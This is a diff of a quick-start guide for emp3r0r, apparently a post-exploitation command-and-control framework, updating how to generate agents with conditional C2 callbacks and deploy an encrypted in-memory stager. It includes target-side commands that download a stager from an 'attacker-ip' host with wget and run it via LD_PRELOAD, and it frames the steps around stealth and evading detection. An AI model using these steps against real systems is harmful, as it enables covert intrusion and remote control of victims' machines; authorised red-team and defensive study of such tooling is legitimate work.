@@ -19,31 +19,35 @@ emp3r0r client --c2-port 12345 --server-wg-key 'key...' --c2-host your.domain.co
 
 This will launch the console interface.
 
-## 2. Generate an Agent
+## 2. Generate an Agent (with Conditional C2)
 
-You need to generate an agent binary to run on the target machine.
+Generate the agent from the console and enable conditional C2 so it only calls home when your indicator is online. Use a non-zero `--indicator-wait-max` or the feature stays off.
 
 ```bash
-# In the emp3r0r console
-generate --type linux_executable --arch amd64
+# In the emp3r0r console (validate flags in generate cmd)
+generate --type linux_executable --arch amd64 \
+    --indicator https://example.com/ok.txt \
+    --indicator-wait-min 60 --indicator-wait-max 180
 ```
 
-Common flags:
+Key flags (see `generate -h`):
 
-- `--type`: Payload type (e.g., `linux_executable`, `linux_so`, `windows_executable`, `windows_dll`). Default: `linux_executable`.
-- `--arch`: Target architecture (e.g., `amd64`, `386`, `arm64`). Default: `amd64`.
-- `--cc`: C2 server address (automatically detected from certificate).
+- `--type`: Payload type (`linux_executable`, `linux_so`, `windows_executable`, `windows_dll`).
+- `--arch`: Target architecture (`amd64`, `386`, `arm64`, ...).
+- `--indicator`: URL agents must reach before contacting C2.
+- `--indicator-wait-min` / `--indicator-wait-max`: Randomized delay between indicator checks. **`--indicator-wait-max` must be > 0** to enable conditional C2.
+- `--cc`, `--proxy`, `--cdn`, `--kcp`: Transport options as needed.
 
-The generated agent will be saved in the `emp3r0r-data/agent` directory.
+The generated agent is saved under `~/.emp3r0r` (default workspace).
 
-## 3. (Optional) Set up a Stager
+## 3. Set up a Stager (recommended for stealth)
 
-If you want to deliver the agent via a small stager payload:
+Use the stager to keep the full agent encrypted at rest and only decrypt in memory on the target.
 
-1.  **Start a Listener**: Run the standalone listener tool `emp3r0r-listener`.
-    - See [Listener](Listener.md) for details.
-2.  **Configure Stager**: Use the `stager` module to generate a stager binary.
-    - See [Linux Stager](Linux-Stager.md) for details.
+1. **Host the encrypted payload**: From the console, run `use stager`, set `DOWNLOAD_HOST`, `DOWNLOAD_PORT`, `DOWNLOAD_PATH`, `DOWNLOAD_KEY`, choose `BUILD_EXE`/`ARCH`, then `run` to build the stager and place the encrypted payload on your HTTP host.
+2. **Serve the payload**: Use `emp3r0r-listener` or any HTTP server to serve the encrypted payload at the configured path.
+3. **Deploy stager to target**: Drop `stager.so` (preferred) or the executable to the target.
+4. **Execute**: For `.so`, load via `LD_PRELOAD=./stager.so <benign_cmd>`; for exe, run it directly. The stager fetches, decrypts, and runs the agent in memory, then obeys the conditional C2 indicator before contacting C2.
 
 ## 4. Deploy to Target
 
@@ -51,16 +55,17 @@ Transfer the agent (or stager) to the target machine. You can use `scp`, `curl`,
 
 ### Execution
 
-If you are using a **stager** (recommended for stealth), especially a shared object (`.so`):
+- **Stager path (recommended)**
 
 ```bash
-# On target machine
+# On target
 wget http://attacker-ip:8000/stager.so
-# Execute via LD_PRELOAD (stealthy)
-LD_PRELOAD=./stager.so ls
+LD_PRELOAD=./stager.so ls   # or run stager executable directly
 ```
 
-If you are using a standalone executable:
+The stager pulls the encrypted agent, decrypts in memory, and the agent waits on your indicator before dialing C2.
+
+- **Standalone agent**
 
 ```bash
 chmod +x agent
